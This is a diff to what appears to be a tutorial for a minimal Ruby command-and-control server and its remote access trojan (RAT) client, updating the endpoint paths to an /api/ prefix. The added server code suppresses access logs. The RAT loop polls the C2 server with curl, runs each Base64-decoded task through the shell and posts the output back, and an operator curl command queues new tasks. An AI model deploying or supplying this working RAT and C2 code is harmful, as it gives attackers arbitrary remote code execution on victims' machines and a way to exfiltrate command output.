@@ -17,14 +17,14 @@ require 'webrick'
 require 'base64'
 include WEBrick
 
-# Uncomment the following patch to reduce console logs
-#module WEBrick
-#  class HTTPServer
-#    def access_log(a, b, c)
-#      nil
-#    end
-#  end
-#end
+#comment the following patch to increase console logs
+module WEBrick
+  class HTTPServer
+    def access_log(a, b, c)
+      nil
+    end
+  end
+end
 
 server = WEBrick::HTTPServer.new :Port => 1337
 
@@ -33,7 +33,7 @@ $commands = {}
 
 class RestServlet < HTTPServlet::AbstractServlet
  def do_GET(req,res)
-   rat = req.path[1..-1].split('/')[1]
+   rat = req.path[1..-1].split('/')[2]
    if $commands[rat] == '' then
      res.body = ''
    else
@@ -50,8 +50,8 @@ class RestServlet < HTTPServlet::AbstractServlet
  end
 
  def do_POST(req,res)
-   id = req.path[1..-1].split('/')[1]
-   verb = req.path[1..-1].split('/')[2]
+   id = req.path[1..-1].split('/')[2]
+   verb = req.path[1..-1].split('/')[3]
    #allow us to change the command with a special POST request
    #curl -X POST -d 'id' http://localhost:1337/rats/rat123/add_task
    if verb == 'add_task' then
@@ -78,12 +78,12 @@ Bare bones RAT code:
 ```ruby
 require 'base64'
 while true
-  task = `curl -s http://localhost:1337/rats/myrat123/get_task`
+  task = `curl -s http://localhost:1337/api/rats/myrat123/get_task`
   if task != '' then
     task_id = task.split(':')[0]
     task = task.split(':')[1]
     output = `#{Base64.decode64(task)}`
-    `curl -s -X POST -d "#{Base64.encode64(output)}" http://localhost:1337/tasks/#{task_id}/task_io`
+    `curl -s -X POST -d "#{Base64.encode64(output)}" http://localhost:1337/api/tasks/#{task_id}/task_io`
   end
   sleep 5
 end
@@ -91,7 +91,7 @@ end
 
 By running the above RAT, we achieve arbitrary code execution on the target system. The operator can specify the next command to run using curl:
 
-`curl -X POST -d 'id' http://localhost:1337/rats/myrat123/add_task`
+`curl -X POST -d 'id' http://localhost:1337/api/rats/myrat123/add_task`
 
 Note that as a matter of convention, each instruction from the C2 Server, or 'task', is given a unique task ID. Because RATs may need to process special characters in their instuctions, each instruction is also Base64 encoded in transit. Each task_id and task instruction is delivered in a ':' seperated pair to minimize and simplify processing these two values.
 
